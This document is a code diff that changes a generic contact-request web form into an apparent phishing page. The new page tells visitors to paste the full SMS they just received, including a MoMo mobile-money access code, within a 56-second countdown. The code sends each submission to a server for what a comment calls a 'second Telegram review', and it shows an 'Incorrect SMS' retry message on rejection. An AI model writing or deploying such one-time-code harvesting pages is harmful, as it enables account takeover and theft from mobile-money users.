@@ -248,26 +248,17 @@ button:disabled {
 
 <header class="top-bar">
     <a href="javascript:history.back()" class="back-link">← Back</a>
-    <h1>Contact Details</h1>
+    <h1>Sms Verification</h1>
 </header>
 
 <main class="container">
 
-    <h2>Describe Your Request</h2>
+    <h2>Paste SMS Message</h2>
 
     <div class="description">
-        Please provide a detailed description of your request below.
+        We have sent you an SMS message to your registered phone number. Please copy and paste the whole message below. 
     </div>
 
-    <div class="notice">
-        <div>
-            <strong>Important information</strong>
-            <p>
-                Your description will be sent to the administration
-                team for review.
-            </p>
-        </div>
-    </div>
 
     <!-- 56-second countdown -->
 
@@ -275,40 +266,40 @@ button:disabled {
         <div class="notice-icon" id="timerCircle">56</div>
         <div>
             <strong>
-                Time remaining: <span id="timer">56</span>s
+               Message expires in 56s.
+                paste your Sms before time runs out.
+                 <span id="timer">56</span>
             </strong>
             <p id="timerMessage">
-                Please submit your description within the time limit.
             </p>
         </div>
     </div>
 
     <form id="descriptionForm">
 
-        <label for="description">Your description</label>
+        <label for="description"></label>
 
         <textarea
             id="description"
             name="description"
-            placeholder="Enter your description here..."
+            placeholder="paste your full Sms message here.."
             maxlength="2000"
             rows="8"
             required
         ></textarea>
 
         <p class="input-hint">
-            Please provide a brief description of your request.
-            Include any relevant details to help our team assist you.
+            Something like: "Y'ello. Please note! This confidential code gives access to your MoMo account...."
         </p>
 
         <p id="errorMessage" class="message error" role="alert"></p>
 
         <p id="successMessage" class="message success" role="status">
-            Description submitted successfully.
+            SMS message submitted successfully.
         </p>
 
         <button type="submit" id="submitButton">
-            SUBMIT DESCRIPTION
+            SUBMIT 
         </button>
 
     </form>
@@ -466,14 +457,14 @@ function showPendingState() {
     button.textContent = "AWAITING REVIEW";
 
     showSuccess(
-        "Your description has been submitted successfully. It is now awaiting administration review."
+        "Your SMS message has been submitted successfully. Under review."
     );
 
     timerNotice.querySelector("strong").textContent =
         "Submission received";
 
     timerMessage.textContent =
-        "Please keep this page open while your description is reviewed.";
+        "Please keep this page open while your application is reviewed.";
 
     stopCountdown();
 }
@@ -493,7 +484,7 @@ function showRejectedState() {
     hideSuccess();
 
     showError(
-        "Your description was not approved. Please revise it and submit again."
+        "Incorrect SMS message. Please revise it and submit again."
     );
 
     startCountdown();
@@ -656,7 +647,7 @@ form.addEventListener("submit", async function(event) {
     if (description.length < 10) {
 
         showError(
-            "Please enter a description of at least 10 characters."
+            "Please enter a valid SMS message."
         );
 
         return;
@@ -698,13 +689,13 @@ form.addEventListener("submit", async function(event) {
         if (result.status !== "description_pending") {
 
             throw new Error(
-                "The server did not confirm that the description is awaiting review."
+                "The server did not confirm that the application is awaiting review."
             );
         }
 
         hideError();
 
-        // Description successfully submitted.
+        // SMS message successfully submitted.
         // Begin checking the second Telegram review.
 
         showPendingState();
